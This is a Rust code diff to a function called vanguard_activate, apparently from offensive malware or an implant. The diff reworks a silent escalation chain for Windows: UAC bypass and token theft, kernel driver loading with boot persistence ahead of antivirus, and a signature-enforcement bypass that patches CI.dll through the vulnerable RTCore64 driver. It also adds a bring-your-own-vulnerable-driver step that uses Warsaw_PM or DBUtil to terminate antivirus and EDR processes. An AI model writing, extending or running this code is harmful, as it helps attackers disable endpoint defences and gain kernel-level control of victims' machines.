@@ -164,14 +164,13 @@ pub async fn vanguard_activate() -> u32 {
     // Step 0: Silent Ring-0 Escalation Chain (ALL OS, no admin prompts)
     // ═══════════════════════════════════════════════════════════════════════
     //
-    // Order of operations:
-    //   A) Check if ZTL or BYOVD driver already loaded (from previous run / boot service)
-    //   B) Run privesc chain → get SYSTEM/admin token without prompts
-    //   C) Try NtLoadDriver to load ZTL's own kernel driver (primary, most powerful)
-    //   D) If NtLoadDriver fails, try BYOVD chain (uses signed vulnerable drivers)
-    //   E) If all fail → stay in ring-3 (current behavior)
-    //
-    // On success with BOOT_START: next reboot, driver loads before AV — automatic forever.
+    // Production order (no test signing, no bcdedit):
+    //   A) Already loaded?  → use it
+    //   B) privesc()        → token theft / SilentCleanup / UAC bypass
+    //   C) NtLoadDriver     → ZtlDriver (needs signed .sys in System32)
+    //   C.5) DSE bypass     → RTCore64 patches CI.dll → load unsigned ZtlDriver
+    //   D) BYOVD kill-AV    → Warsaw_PM / DBUtil (AV termination only)
+    //   E) ring-3 fallback  → all stealth in userland
     {
         #[cfg(target_os = "windows")]
         {
@@ -182,36 +181,55 @@ pub async fn vanguard_activate() -> u32 {
             } else if driver_loader::is_any_driver_loaded() {
                 info!("[vanguard] ✓ BYOVD driver already loaded — kill-AV ready");
             } else {
-                // ── B: Escalate privileges ───────────────────────────────
+                // ── B: Silent privilege escalation (no prompts) ──────────
                 let priv_level = privesc::escalate().await;
                 info!("[vanguard] Privilege level: {}", priv_level);
 
-                // ── C: Try NtLoadDriver (ZTL's own kernel driver) ────────
-                let mut ring0_via_nt = false;
+                // ── C: NtLoadDriver (requires signed .sys or test mode) ──
+                let mut ring0_ok = false;
                 if priv_level >= privesc::PrivLevel::Admin {
-                    match nt_loader::load_ztl_driver().await {
-                        Ok(r) if r.success => {
+                    if let Ok(r) = nt_loader::load_ztl_driver().await {
+                        if r.success {
                             info!("[vanguard] ✓ ZtlDriver loaded via NtLoadDriver");
                             if r.persisted_as_boot {
-                                info!("[vanguard] ✓ Boot persistence set — driver auto-loads on reboot");
+                                info!("[vanguard] ✓ BOOT_START — auto-loads on every reboot");
                             }
-                            ring0_via_nt = true;
+                            ring0_ok = true;
                         }
-                        Ok(_) | Err(_) => {
-                            debug!("[vanguard] NtLoadDriver failed — trying BYOVD chain");
+                    }
+                    if !ring0_ok {
+                        debug!("[vanguard] NtLoadDriver skipped/failed — trying DSE bypass");
+                    }
+                }
+
+                // ── C.5: DSE bypass (PRODUCTION — no signing needed) ────
+                // RTCore64 IOCTL → patches g_CiEnabled in CI.dll (kernel)
+                // NtLoadDriver runs while DSE=0 → DSE restored immediately
+                if !ring0_ok {
+                    match driver_loader::load_with_dse_bypass().await {
+                        Ok(()) => {
+                            info!("[vanguard] ✓ ZtlDriver via DSE bypass (RTCore64 → CI.dll patch)");
+                            info!("[vanguard] ✓ No signing needed — production ring-0 active");
+                            ring0_ok = true;
+                        }
+                        Err(e) => {
+                            debug!("[vanguard] DSE bypass: {} — BYOVD kill-AV fallback", e);
                         }
                     }
                 }
 
-                // ── D: BYOVD fallback (signed vulnerable drivers) ────────
-                if !ring0_via_nt {
+                // ── D: BYOVD kill-AV fallback ────────────────────────────
+                // Even without ZtlDriver, Warsaw_PM/DBUtil can kill AV procs
+                if !ring0_ok {
                     match driver_loader::silent_load().await {
-                        Ok(result) if result.success => {
-                            info!("[vanguard] ✓ BYOVD: {} loaded — kill-AV/EDR ready",
-                                result.driver_name);
+                        Ok(r) if r.success => {
+                            info!("[vanguard] ✓ BYOVD: {} — kill-AV/EDR ready", r.driver_name);
                         }
-                        Ok(_) | Err(_) => {
-                            debug!("[vanguard] All ring-0 paths failed — staying ring-3");
+                        Ok(_) => {
+                            debug!("[vanguard] All ring-0 paths failed — ring-3 only");
+                        }
+                        Err(e) => {
+                            debug!("[vanguard] All ring-0 paths failed ({}): ring-3 only", e);
                         }
                     }
                 }
@@ -238,6 +256,8 @@ pub async fn vanguard_activate() -> u32 {
             }
         }
     }
+
+
 
 
     // Step 1 + 2: Detect EDR vendor AND init kernel driver in PARALLEL.
